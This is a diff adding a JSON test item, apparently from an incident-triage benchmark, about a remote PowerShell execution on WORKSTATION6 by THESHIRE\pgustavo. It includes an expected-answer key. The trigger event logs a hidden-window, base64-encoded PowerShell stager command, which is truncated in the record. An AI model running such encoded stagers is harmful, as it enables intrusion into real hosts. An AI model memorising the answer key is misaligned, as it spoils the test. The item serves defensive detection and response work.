@@ -1,0 +1,416 @@
+{
+  "incident_key": "SDWIN-200921001437",
+  "split": "test",
+  "category": "lateral_movement",
+  "expected": {
+    "techniques": [
+      "T1047"
+    ],
+    "tactic": "lateral-movement",
+    "actions": [
+      "isolate_host",
+      "disable_account",
+      "revoke_sessions"
+    ]
+  },
+  "requests": [
+    {
+      "about_label": true,
+      "request": {
+        "tenant_id": "079d6f86-e450-431b-9462-1b4352260604",
+        "incident": {
+          "id": "1fb33891-d420-573e-b927-277e19fac51f",
+          "number": 1,
+          "title": "Remote execution on WORKSTATION6 by THESHIRE\\pgustavo from 172.18.39.5",
+          "severity": "high",
+          "status": "new",
+          "risk_score": 35,
+          "techniques": [
+            "T1021",
+            "T1047",
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "first_seen": "2020-09-21T04:14:53.000Z",
+          "last_seen": "2020-09-21T04:14:53.831Z"
+        },
+        "entities": [
+          {
+            "ref": "c143e39f-d41b-5604-b76e-77da1a1be44e",
+            "type": "asset",
+            "name": "WORKSTATION6",
+            "role": "involved",
+            "facts": {
+              "criticality": "medium",
+              "role": "workstation",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "858bc422-9e49-5ed1-917d-226226f7ff6a",
+            "type": "asset",
+            "name": "WORKSTATION5",
+            "role": "involved",
+            "facts": {
+              "criticality": "medium",
+              "role": "workstation",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "d6e294a9-95b1-5fd2-96da-fc199295453f",
+            "type": "asset",
+            "name": "unnamed host d6e294a9",
+            "role": "involved",
+            "facts": {
+              "criticality": "medium",
+              "role": null,
+              "resolved": true
+            }
+          },
+          {
+            "ref": "e6e39296-6014-5f8e-ac1b-bfbd69a273fd",
+            "type": "identity",
+            "name": "THESHIRE\\pgustavo",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          }
+        ],
+        "events": [
+          {
+            "ref": "8f09af45-ea78-540d-9185-5113168ac91c",
+            "time": "2020-09-21T04:14:53.000Z",
+            "host": "WORKSTATION6",
+            "action": "logon_success",
+            "summary": "logon_success · by THESHIRE\\pgustavo",
+            "techniques": [],
+            "role": "member"
+          },
+          {
+            "ref": "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+            "time": "2020-09-21T04:14:53.000Z",
+            "host": "WORKSTATION6",
+            "action": "logon_success",
+            "summary": "logon_success · by THESHIRE\\pgustavo",
+            "techniques": [],
+            "role": "member"
+          },
+          {
+            "ref": "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+            "time": "2020-09-21T04:14:53.000Z",
+            "host": "WORKSTATION6",
+            "action": "logon_success",
+            "summary": "logon_success · by THESHIRE\\pgustavo",
+            "techniques": [],
+            "role": "member"
+          },
+          {
+            "ref": "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+            "time": "2020-09-21T04:14:53.000Z",
+            "host": "WORKSTATION6",
+            "action": "logon_success",
+            "summary": "logon_success · by THESHIRE\\pgustavo",
+            "techniques": [],
+            "role": "member"
+          },
+          {
+            "ref": "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0",
+            "time": "2020-09-21T04:14:53.831Z",
+            "host": "WORKSTATION6",
+            "action": "process_start",
+            "summary": "process_start · by THESHIRE\\pgustavo · C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzAC",
+            "techniques": [
+              "T1059.001",
+              "T1047"
+            ],
+            "role": "trigger"
+          }
+        ],
+        "matches": [
+          {
+            "ref": "3ed0f838-56f5-4439-9199-640d36e9f9b4",
+            "rule_id": "R9_REMOTE_EXECUTION",
+            "explanation": [
+              {
+                "step": "network logon from another machine",
+                "summary": "THESHIRE\\pgustavo logged on to WORKSTATION6 over the network from 172.18.39.5",
+                "event_id": "8f09af45-ea78-540d-9185-5113168ac91c"
+              },
+              {
+                "step": "remote execution on the host",
+                "summary": "PowerShell: powershell.exe on WORKSTATION6",
+                "event_id": "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+              }
+            ]
+          },
+          {
+            "ref": "3ffd540c-aeb5-44ce-8702-641aed1e8c65",
+            "rule_id": "R9_REMOTE_EXECUTION",
+            "explanation": [
+              {
+                "step": "network logon from another machine",
+                "summary": "THESHIRE\\pgustavo logged on to WORKSTATION6 over the network from 172.18.39.5",
+                "event_id": "c5e6615f-7afd-5c76-b58e-19fb6076e970"
+              },
+              {
+                "step": "remote execution on the host",
+                "summary": "PowerShell: powershell.exe on WORKSTATION6",
+                "event_id": "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+              }
+            ]
+          },
+          {
+            "ref": "c5f5931e-f74a-47ff-b376-3c1dff1e3cd0",
+            "rule_id": "R9_REMOTE_EXECUTION",
+            "explanation": [
+              {
+                "step": "network logon from another machine",
+                "summary": "THESHIRE\\pgustavo logged on to WORKSTATION6 over the network from 172.18.39.5",
+                "event_id": "e04757f3-096d-5eaa-9d91-1b57a5e2650b"
+              },
+              {
+                "step": "remote execution on the host",
+                "summary": "PowerShell: powershell.exe on WORKSTATION6",
+                "event_id": "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+              }
+            ]
+          },
+          {
+            "ref": "6db0b312-d44d-44c9-89bf-71d523aa8bd9",
+            "rule_id": "R9_REMOTE_EXECUTION",
+            "explanation": [
+              {
+                "step": "network logon from another machine",
+                "summary": "THESHIRE\\pgustavo logged on to WORKSTATION6 over the network from 172.18.39.5",
+                "event_id": "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9"
+              },
+              {
+                "step": "remote execution on the host",
+                "summary": "PowerShell: powershell.exe on WORKSTATION6",
+                "event_id": "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+              }
+            ]
+          }
+        ],
+        "risk_factors": [
+          {
+            "name": "severity",
+            "contribution": 15,
+            "reason": "incident severity is high"
+          },
+          {
+            "name": "stage",
+            "contribution": 7,
+            "reason": "furthest attack stage reached: execution"
+          },
+          {
+            "name": "asset_criticality",
+            "contribution": 6,
+            "reason": "most critical asset involved is medium"
+          },
+          {
+            "name": "privileged_identity",
+            "contribution": 0,
+            "reason": "no privileged account involved"
+          },
+          {
+            "name": "blast_radius",
+            "contribution": 12,
+            "reason": "from what the attacker holds, 1 more asset(s) and 1 crown jewel(s) are reachable"
+          },
+          {
+            "name": "path_to_crown_jewel",
+            "contribution": 10,
+            "reason": "a crown jewel is 1 hop(s) away; weakest link is observed"
+          },
+          {
+            "name": "exploitable_vulnerability",
+            "contribution": 0,
+            "reason": "no exploitable vulnerability on involved assets"
+          },
+          {
+            "name": "spread",
+            "contribution": 3.3,
+            "reason": "3 host(s) involved"
+          },
+          {
+            "name": "confidence",
+            "contribution": 0,
+            "reason": "score scaled by confidence 0.75"
+          },
+          {
+            "name": "recency",
+            "contribution": 0,
+            "reason": "no new activity for 46268 h"
+          }
+        ],
+        "actions": [
+          {
+            "action_type": "isolate_host",
+            "target_id": "858bc422-9e49-5ed1-917d-226226f7ff6a",
+            "status": "awaiting_approval"
+          }
+        ],
+        "catalog": [
+          {
+            "action_type": "collect_triage",
+            "target_type": "asset",
+            "description": "Collect a triage package (process list, autoruns, recent logs) from the host",
+            "candidates": [
+              {
+                "id": "c143e39f-d41b-5604-b76e-77da1a1be44e",
+                "label": "WORKSTATION6",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "8f09af45-ea78-540d-9185-5113168ac91c",
+                  "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+                  "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+                  "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+                  "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+                ]
+              },
+              {
+                "id": "858bc422-9e49-5ed1-917d-226226f7ff6a",
+                "label": "WORKSTATION5",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": []
+              },
+              {
+                "id": "d6e294a9-95b1-5fd2-96da-fc199295453f",
+                "label": "unnamed host d6e294a9",
+                "facts": {
+                  "criticality": "medium",
+                  "role": null,
+                  "resolved": true
+                },
+                "evidence": []
+              }
+            ]
+          },
+          {
+            "action_type": "isolate_host",
+            "target_type": "asset",
+            "description": "Network-isolate the host (EDR containment)",
+            "candidates": [
+              {
+                "id": "c143e39f-d41b-5604-b76e-77da1a1be44e",
+                "label": "WORKSTATION6",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "8f09af45-ea78-540d-9185-5113168ac91c",
+                  "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+                  "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+                  "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+                  "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+                ]
+              },
+              {
+                "id": "858bc422-9e49-5ed1-917d-226226f7ff6a",
+                "label": "WORKSTATION5",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": []
+              },
+              {
+                "id": "d6e294a9-95b1-5fd2-96da-fc199295453f",
+                "label": "unnamed host d6e294a9",
+                "facts": {
+                  "criticality": "medium",
+                  "role": null,
+                  "resolved": true
+                },
+                "evidence": []
+              }
+            ]
+          },
+          {
+            "action_type": "disable_account",
+            "target_type": "identity",
+            "description": "Disable the account in the directory",
+            "candidates": [
+              {
+                "id": "e6e39296-6014-5f8e-ac1b-bfbd69a273fd",
+                "label": "THESHIRE\\pgustavo",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "8f09af45-ea78-540d-9185-5113168ac91c",
+                  "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+                  "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+                  "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+                  "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "reset_password",
+            "target_type": "identity",
+            "description": "Force a password reset at next logon and invalidate the current one",
+            "candidates": [
+              {
+                "id": "e6e39296-6014-5f8e-ac1b-bfbd69a273fd",
+                "label": "THESHIRE\\pgustavo",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "8f09af45-ea78-540d-9185-5113168ac91c",
+                  "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+                  "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+                  "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+                  "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_type": "identity",
+            "description": "Revoke the account’s sessions and Kerberos tickets",
+            "candidates": [
+              {
+                "id": "e6e39296-6014-5f8e-ac1b-bfbd69a273fd",
+                "label": "THESHIRE\\pgustavo",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "8f09af45-ea78-540d-9185-5113168ac91c",
+                  "c5e6615f-7afd-5c76-b58e-19fb6076e970",
+                  "e04757f3-096d-5eaa-9d91-1b57a5e2650b",
+                  "e198b2b9-c9ea-54cd-aba3-5e3e96ca07a9",
+                  "5ca821ae-1f36-53c3-b00e-5f3fab70f9f0"
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    }
+  ]
+}
